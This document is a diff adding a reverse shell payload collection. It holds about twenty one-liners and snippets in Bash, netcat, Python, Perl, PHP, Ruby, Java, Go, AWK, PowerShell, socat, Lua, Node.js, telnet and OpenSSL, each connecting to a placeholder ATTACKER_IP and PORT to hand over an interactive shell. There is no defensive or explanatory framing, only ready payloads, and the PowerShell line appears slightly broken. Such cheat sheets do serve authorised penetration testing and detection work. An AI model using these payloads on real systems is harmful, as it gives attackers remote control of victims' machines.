@@ -1,0 +1,74 @@
+# Reverse Shell Payload Collection
+# Replace ATTACKER_IP and PORT with actual values
+
+# ===== BASH =====
+bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1
+bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/PORT 0>&1'
+0<&196;exec 196<>/dev/tcp/ATTACKER_IP/PORT; sh <&196 >&196 2>&196
+
+# ===== NETCAT =====
+nc -e /bin/sh ATTACKER_IP PORT
+nc -e /bin/bash ATTACKER_IP PORT
+nc -c bash ATTACKER_IP PORT
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER_IP PORT >/tmp/f
+
+# ===== PYTHON =====
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKER_IP",PORT));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKER_IP",PORT));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+
+# ===== PERL =====
+perl -e 'use Socket;$i="ATTACKER_IP";$p=PORT;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
+
+# ===== PHP =====
+php -r '$sock=fsockopen("ATTACKER_IP",PORT);exec("/bin/sh -i <&3 >&3 2>&3");'
+
+php -r '$sock=fsockopen("ATTACKER_IP",PORT);shell_exec("/bin/sh -i <&3 >&3 2>&3");'
+
+php -r '$sock=fsockopen("ATTACKER_IP",PORT);`/bin/sh -i <&3 >&3 2>&3`;'
+
+# ===== RUBY =====
+ruby -rsocket -e'f=TCPSocket.open("ATTACKER_IP",PORT).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+
+ruby -rsocket -e 'exit if fork;c=TCPSocket.new("ATTACKER_IP","PORT");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
+
+# ===== JAVA =====
+r = Runtime.getRuntime()
+p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/ATTACKER_IP/PORT;cat <&5 | while read line; do \$line 2>&5 >&5; done"] as String[])
+p.waitFor()
+
+# ===== GOLANG =====
+echo 'package main;import"os/exec";import"net";func main(){c,_:=net.Dial("tcp","ATTACKER_IP:PORT");cmd:=exec.Command("/bin/sh");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/t.go && go run /tmp/t.go && rm /tmp/t.go
+
+# ===== AWK =====
+awk 'BEGIN {s = "/inet/tcp/0/ATTACKER_IP/PORT"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/null
+
+# ===== POWERSHELL (Windows) =====
+powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sockets.TCPClient("ATTACKER_IP",PORT);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
+
+# ===== SOCAT =====
+socat tcp-connect:ATTACKER_IP:PORT exec:"bash -li",pty,stderr,setsid,sigint,sane
+
+# ===== LUA =====
+lua -e "require('socket');require('os');t=socket.tcp();t:connect('ATTACKER_IP','PORT');os.execute('/bin/sh -i <&3 >&3 2>&3');"
+
+# ===== NODEJS =====
+(function(){
+    var net = require("net"),
+        cp = require("child_process"),
+        sh = cp.spawn("/bin/sh", []);
+    var client = new net.Socket();
+    client.connect(PORT, "ATTACKER_IP", function(){
+        client.pipe(sh.stdin);
+        sh.stdout.pipe(client);
+        sh.stderr.pipe(client);
+    });
+    return /a/;
+})();
+
+# ===== TELNET =====
+TF=$(mktemp -u);mkfifo $TF && telnet ATTACKER_IP PORT 0<$TF | /bin/sh 1>$TF
+
+# ===== OPENSSL =====
+mkfifo /tmp/s; /bin/sh -i < /tmp/s 2>&1 | openssl s_client -quiet -connect ATTACKER_IP:PORT > /tmp/s; rm /tmp/s
+
